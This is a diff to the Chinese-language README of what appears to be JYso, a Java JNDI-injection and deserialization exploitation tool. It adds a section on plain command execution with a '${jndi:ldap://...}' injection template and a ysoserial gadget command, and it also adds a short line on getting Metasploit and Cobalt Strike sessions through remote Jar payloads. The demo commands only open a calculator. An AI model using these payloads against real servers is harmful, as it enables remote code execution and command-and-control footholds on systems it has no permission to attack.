@@ -310,3 +310,19 @@ ldap://127.0.0.1:1389/Deserialization/SignedObject/command/Base64/CC:commonscoll
 ```
 java -jar JYso-[version].jar -y -g [Gadget] -p "CC:CommonsCollections6:b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==:1:10000" 
 ```
+
+# 普通命令执行
+
++ JNDI-Injection-Exploit 用法：
+```
+${jndi:ldap://127.0.0.1:1389/[Basic or TomcatBypass ]/command/base64/[base64cmd]}
+```
+
++ ysoserial
+```
+java -jar JYso-[version].jar -y -g [Gadget] -p "calc" 
+```
+
+# MSF/CS 上线
+
+使用 MSF 的上线载荷配合远程 Jar 包调用完成 MSF 上线，后续可转 CS。
